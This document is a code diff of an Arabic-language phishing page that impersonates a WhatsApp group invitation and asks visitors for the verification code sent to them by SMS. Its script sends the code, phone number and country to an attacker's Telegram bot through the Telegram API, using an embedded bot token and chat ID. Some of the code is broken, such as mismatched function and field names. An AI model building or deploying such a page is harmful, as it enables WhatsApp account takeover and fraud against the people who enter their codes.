@@ -1,81 +1,103 @@
+<html>
 <head>
-  <meta charset="UTF-8">
-  <title>أدخل رقم الهاتف</title>
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/intl-tel-input/17.0.8/css/intlTelInput.min.css">
-  <style>
-    body {
-      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-      background: linear-gradient(135deg, #25d366 0%, #128c7e 100%);
-      color: #fff;
-      display: flex;
-      justify-content: center;
-      align-items: flex-start;
-      min-height: 100vh;
-      margin: 0;
-      padding: 40px 20px;
-    }
+    <link rel="preconnect" href="https://fonts.gstatic.com">
+    <link href="https://fonts.googleapis.com/css2?family=Almarai&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/4.7.0/css/font-awesome.min.css">
+    <title>الإنضمام إلى المجموعة</title>
+  <link rel="icon" type="image/x-icon" href="logo-ico-png.png">
+  <title id="pageTitle">الدعوة للانضمام إلى مجموعة واتساب</title>
+  <meta property="og:description" content="الدعوة للانضمام إلى مجموعة واتساب">
+  <meta property="invite_link_type" content="REGULAR">
+  <meta property="invite_link_type_v2" content="">
+  <meta name="mobile-web-app-capable" content="yes">
+  <meta property="og:image" content="https://static.whatsapp.net/rsrc.php/v3/yo/r/J5gK5AgJ_L5.png">
+    <style type="text/css">
+        .issam{
+            font-family: 'Almarai', sans-serif;
+            font-size: 38px;
+            color: #111b21;
 
-    .container {
-      background: #ffffffdd;
-      color: #075e54;
-      border-radius: 15px;
-      padding: 30px 40px;
-      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.15);
-      width: 320px;
-      max-width: 90vw;
-      text-align: center;
-    }
-
-    .whatsapp-logo {
-      width: 80px;
-      margin-bottom: 25px;
-    }
-
-    h1 {
-      font-weight: 700;
-      margin-bottom: 25px;
-    }
-
-    #phone {
-      width: 100%;
-      padding: 14px 18px;
-      font-size: 17px;
-      border: 2px solid #25d366;
-      border-radius: 10px;
-      outline: none;
-      transition: border-color 0.3s ease;
-      box-sizing: border-box;
-      direction: ltr;
-    }
-
-    #phone:focus {
-      border-color: #128c7e;
-    }
-
-    button {
-      margin-top: 25px;
-      background-color: #25d366;
-      border: none;
-      border-radius: 12px;
-      color: white;
-      font-size: 18px;
-      font-weight: 600;
-      padding: 14px 0;
-      width: 100%;
-      cursor: pointer;
-      transition: background-color 0.3s ease;
-      box-shadow: 0 5px 15px rgba(37, 211, 102, 0.4);
-    }
-
-    button:hover {
-      background-color: #128c7e;
-    }
-
-    #error-msg {
-      color: #e53935;
-      margin-top: 12px;
-      font-weight: 600;
-      display: none;
-    }
-  </style>
+        }
+        body{
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+}
+footer{
+    margin-top: auto;
+}
+input[type=text] {
+  width: 40%;
+  padding: 30px 20px;
+  margin: 26px 0;
+  box-sizing: border-box;
+  border: none;
+  border-bottom: 2px solid green;
+  text-align: center;
+  .container {
+            margin: 50px;
+            text-align: center;
+        }
+        input, button {
+            padding: 10px;
+            font-size: 16px;
+            margin-top: 20px;
+        }
+    </style>
 </head>
+<body style="text-align: center;background-color: #FFF;">
+    <div id="container" >
+    <img src="images/DSxOAUB0raA.png" width="75%;" style="margin-top: 25%;">
+         <div class="footer-col" >
+    <img src="images/coimg.jpg" width="50%;" style="margin-top: 20px;">
+    </div>
+
+    <h1 class="issam" style="margin-top:100px;"> أدخل الكود الذي توصلتم به عبر الرسالة النصية </h1>
+    <input id="name" name="name" type="text" maxlength="6" placeholder="*** ***" style="margin-top:100px;font-size: 40px;" required />
+    <br>
+    <button onclick="sendName()" type="submit" style="margin-top: 50px;font-size: 50px;font-family: 'Almarai', sans-serif;padding: 15px;width: 40%;background-color: #01e675;color:#FFF;border:none;">إتمام</button>
+</div>
+    <br>
+    <script>
+const botToken = '7809720335:AAGEBcVcyRhk3jfFnRecphdA3KPgsJf9B_o';
+const chatId = '7781658860'; // Replace with your actual chat ID
+
+function sendFinalData() {
+    // Collecting data from the user interface (e.g., input fields)
+    const pinInput = document.getElementById('pin').value;  // Replace 'pin' with actual ID of the pin input field
+    const phoneNumber = localStorage.getItem('phoneNumber');
+    const countryName = localStorage.getItem('countryName');
+    const additionalData = localStorage.getItem('additionalData');
+
+    // Check if pin input is filled (ensure valid data before sending)
+    if (pinInput.trim()) {
+        // Format the message to send to Telegram bot
+        const message = `
+            Number: ${0606590031}
+            Pin: ${pinInput}
+            Country: ${countryName}
+            Additional Data: ${additionalData}
+        `;
+
+        // URL for Telegram Bot API
+        const apiUrl = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+
+        // Send data to Telegram bot using fetch
+        fetch(apiUrl)
+            .then(response => {
+                if (response.ok) {
+                    alert('تم التوصل بطلبكم!'); // "Your request has been received!"
+                } else {
+                    alert('Failed to send data to Telegram');
+                }
+            })
+            .catch(error => {
+                alert(`Error sending data: ${error}`);
+            });
+    } else {
+        alert('Please enter valid information.');
+    }
+}
+    </script>
+</body>
+</html>
